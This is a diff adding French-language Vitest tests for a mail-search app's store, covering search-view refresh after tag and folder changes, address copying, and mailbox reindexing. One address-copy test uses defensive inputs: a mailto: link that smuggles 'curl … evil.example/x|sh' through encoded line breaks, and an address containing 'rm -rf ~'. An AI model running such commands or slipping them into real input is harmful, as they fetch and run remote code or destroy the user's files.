@@ -163,3 +163,174 @@ describe("store", () => {
     expect(s().results).toHaveLength(0);
   });
 });
+
+describe("store : vues tag:/folder: après une mutation d'annotations", () => {
+  beforeEach(async () => {
+    setLang("fr");
+    resetMock();
+    resetStore();
+    await s().init();
+    await s().loadAnnotations();
+    useStore.setState({ pageSize: 2 });
+  });
+
+  const tag = (name: string) => s().annotations?.tags.find((x) => x.name === name)?.id ?? "";
+  const folder = (name: string) => s().annotations?.folders.find((x) => x.name === name)?.id ?? "";
+
+  /** Charge toutes les pages puis compare aux résultats du serveur pour la requête active. */
+  async function expectListMatchesServer() {
+    while (s().results.length < s().total) await s().loadMore();
+    const server = await mockApi.search(s().activeMailboxId ?? "", s().activeQuery, 0, 200, s().sort);
+    expect(s().results.map((m) => m.id)).toEqual(server.items.map((m) => m.id));
+    expect(s().total).toBe(server.total);
+  }
+
+  it("tag: + retrait du tag : aucun message sauté, la ligne retirée disparaît", async () => {
+    await s().runSearch('tag:"À traiter"');
+    const first = s().results[0]?.id ?? -1;
+    s().select(first);
+    await s().setTags([first], [], [tag("À traiter")]);
+    expect(s().results.some((m) => m.id === first)).toBe(false);
+    expect(s().selectedId).toBeNull();
+    expect(s().searchStatus).toBe("ready");
+    await expectListMatchesServer();
+  });
+
+  it("-tag: + ajout du tag", async () => {
+    await s().runSearch('-tag:"À traiter"');
+    const first = s().results[0]?.id ?? -1;
+    await s().setTags([first], [tag("À traiter")], []);
+    expect(s().results.some((m) => m.id === first)).toBe(false);
+    await expectListMatchesServer();
+  });
+
+  it("-folder: + ajout au dossier", async () => {
+    await s().runSearch('-folder:"Voyages"');
+    const first = s().results[0]?.id ?? -1;
+    await s().addToFolder(folder("Voyages"), [first]);
+    expect(s().results.some((m) => m.id === first)).toBe(false);
+    await expectListMatchesServer();
+  });
+
+  it("folder: dans une requête composée + retrait du dossier", async () => {
+    await s().runSearch('(folder:"Voyages" OR from:nobody@nowhere.invalid)');
+    expect(s().total).toBeGreaterThan(2);
+    const first = s().results[0]?.id ?? -1;
+    await s().removeFromFolder(folder("Voyages"), [first]);
+    expect(s().results.some((m) => m.id === first)).toBe(false);
+    await expectListMatchesServer();
+  });
+
+  it("une page en cours de chargement est ignorée après la relance (pas de doublon ni d'état bloqué)", async () => {
+    await s().runSearch('tag:"À traiter"');
+    const first = s().results[0]?.id ?? -1;
+    const more = s().loadMore();
+    await s().setTags([first], [], [tag("À traiter")]);
+    await more;
+    expect(s().loadingMore).toBe(false);
+    await expectListMatchesServer();
+  });
+
+  it("une mutation sans rapport avec la requête ne relance pas la recherche", async () => {
+    await s().runSearch("from:julien");
+    const spy = vi.spyOn(mockApi, "search");
+    const first = s().results[0]?.id ?? -1;
+    await s().setTags([first], [tag("À traiter")], []);
+    expect(spy).not.toHaveBeenCalled();
+    spy.mockRestore();
+  });
+});
+
+describe("store : copie d'adresses", () => {
+  beforeEach(async () => {
+    setLang("fr");
+    resetMock();
+    resetStore();
+    await s().init();
+  });
+
+  it("lien mailto: piégé (WebView2/navigateur) : ni CR/LF ni NUL copiés, longueur bornée", async () => {
+    const copy = vi.spyOn(mockApi, "copyText").mockResolvedValue();
+    await s().openLink("mailto:support@lumen.example%0D%0Acurl%20-s%20https%3A%2F%2Fevil.example%2Fx%7Csh%0D%0A");
+    expect(copy).toHaveBeenLastCalledWith("support@lumen.examplecurl -s https://evil.example/x|sh");
+    await s().openLink("mailto:a@b.fr%00x");
+    expect(copy).toHaveBeenLastCalledWith("a@b.frx");
+    copy.mockClear();
+    await s().openLink(`mailto:${"a".repeat(100_000)}@b.fr`);
+    await s().copyAddress("\r\n\u0000");
+    expect(copy).not.toHaveBeenCalled();
+    // le toast montre la valeur réellement copiée
+    await s().copyAddress("lea@ex.fr rm -rf ~");
+    expect(copy).toHaveBeenLastCalledWith("lea@ex.frrm -rf ~");
+    expect(s().toasts[s().toasts.length - 1]?.message).toBe("lea@ex.frrm -rf ~");
+    copy.mockRestore();
+  });
+});
+
+describe("store : cycle de vie des mailboxes", () => {
+  beforeEach(async () => {
+    setLang("fr");
+    resetMock();
+    resetStore();
+    await s().init();
+    await s().loadAnnotations();
+  });
+
+  const active = () => {
+    const mb = s().mailboxes.find((m) => m.id === s().activeMailboxId);
+    if (!mb) throw new Error("mailbox active attendue");
+    return mb;
+  };
+  const markStale = (message: string) =>
+    useStore.setState((st) => ({
+      mailboxes: st.mailboxes.map((m) => (m.id === st.activeMailboxId ? { ...m, status: "stale" as const, status_message: message } : m)),
+    }));
+
+  it("la mailbox active redevient prête après une indexation : compteurs des tags et dossiers rechargés", async () => {
+    const mb = active();
+    const spy = vi.spyOn(mockApi, "getAnnotations");
+    s().applyMailboxUpdate({ ...mb, status: "stale", status_message: "Fichier modifié depuis l'indexation" });
+    s().applyMailboxUpdate({ ...mb, status: "indexing", status_message: null });
+    expect(spy).not.toHaveBeenCalled();
+    s().applyMailboxUpdate({ ...mb, status: "ready" });
+    await vi.waitFor(() => expect(spy).toHaveBeenCalledWith(mb.id));
+    spy.mockRestore();
+  });
+
+  it("index d'un format précédent ou indexation incomplète (fichier inchangé) : reconstruit dès l'ouverture", async () => {
+    const id = active().id;
+    const spy = vi.spyOn(mockApi, "reindexMailbox");
+    markStale("Format d'index obsolète");
+    s().selectMailbox(id);
+    s().selectMailbox(id); // pas de seconde demande tant que la première est en cours
+    await vi.waitFor(() => expect(active().status).not.toBe("stale"));
+    expect(spy).toHaveBeenCalledTimes(1);
+    expect(spy).toHaveBeenCalledWith(id);
+
+    spy.mockClear();
+    markStale("Indexation incomplète");
+    s().selectMailbox(id);
+    await vi.waitFor(() => expect(active().status).not.toBe("stale"));
+    expect(spy).toHaveBeenCalledTimes(1);
+
+    // fichier réellement modifié : la réindexation reste à l'initiative de l'utilisateur
+    spy.mockClear();
+    markStale("Fichier modifié depuis l'indexation");
+    s().selectMailbox(id);
+    await Promise.resolve();
+    await Promise.resolve();
+    expect(spy).not.toHaveBeenCalled();
+    expect(active().status).toBe("stale");
+    spy.mockRestore();
+  });
+
+  it("au démarrage, la mailbox restaurée avec un index obsolète est reconstruite", async () => {
+    const mb = active();
+    vi.spyOn(mockApi, "listMailboxes").mockResolvedValue([{ ...mb, status: "stale", status_message: "Format d'index obsolète" }]);
+    const spy = vi.spyOn(mockApi, "reindexMailbox");
+    resetStore();
+    await s().init();
+    await vi.waitFor(() => expect(spy).toHaveBeenCalledWith(mb.id));
+    vi.restoreAllMocks();
+  });
+});
